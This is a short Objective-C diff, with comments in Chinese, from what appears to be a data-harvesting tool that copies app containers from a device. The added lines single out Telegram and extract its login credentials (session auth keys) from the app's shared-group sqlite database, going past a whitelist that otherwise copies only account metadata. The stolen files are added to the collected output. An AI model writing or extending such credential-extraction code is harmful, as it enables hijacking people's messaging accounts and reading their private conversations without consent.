@@ -2088,6 +2088,21 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
                     NSString *dst = [destBase stringByAppendingPathComponent:gBundle];
                     gf = [self copyTreeFrom:gPath to:dst bytes:&gb limit:glimit];
                 }
+                // Telegram 的登录凭据在群组里的 account-*/postbox/db/db_sqlite，
+                // 白名单只取 accounts-metadata，所以这里单独抽 t0/t1。
+                if ([t.name isEqualToString:@"Telegram"]) {
+                    NSArray<NSString *> *af =
+                        [WQLTelegramAuth extractFromContainer:gPath
+                                                        toDir:destBase
+                                                          log:^(NSString *l) { [self log:@"%@", l]; }];
+                    if (af.count) {
+                        NSMutableArray *mg = [gf mutableCopy] ?: [NSMutableArray array];
+                        [mg addObjectsFromArray:af];
+                        gb += [self sizeOfItemAtPath:af.firstObject];
+                        gf = mg;
+                    }
+                }
+
                 [[WQLEscape shared] releaseHandle:gh];
                 if (!gf.count) {
                     [self log:@"       ⛔ 共享组 %@：没有可采内容", gid];
